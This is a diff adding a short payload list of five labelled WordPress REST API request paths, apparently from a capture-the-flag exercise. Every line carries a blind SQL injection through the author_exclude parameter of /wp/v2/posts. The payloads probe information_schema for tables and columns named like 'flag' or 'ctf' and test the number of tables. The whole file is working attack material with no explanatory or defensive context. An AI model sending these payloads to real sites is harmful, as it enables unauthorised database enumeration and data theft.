@@ -1,0 +1,5 @@
+colflag	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20information_schema.columns%20WHERE%20table_schema%3Ddatabase()%20AND%20column_name%20LIKE%200x25666c616725)%3E0--%20-
+tblflag	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20information_schema.tables%20WHERE%20table_schema%3Ddatabase()%20AND%20table_name%20LIKE%200x25666c616725)%3E0--%20-
+tblctf	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20information_schema.tables%20WHERE%20table_schema%3Ddatabase()%20AND%20(table_name%20LIKE%200x25697363746625%20OR%20table_name%20LIKE%200x2563746625))%3E0--%20-
+tblcnt	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20information_schema.tables%20WHERE%20table_schema%3Ddatabase())%3E12--%20-
+tblcnt2	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20information_schema.tables%20WHERE%20table_schema%3Ddatabase())%3E16--%20-
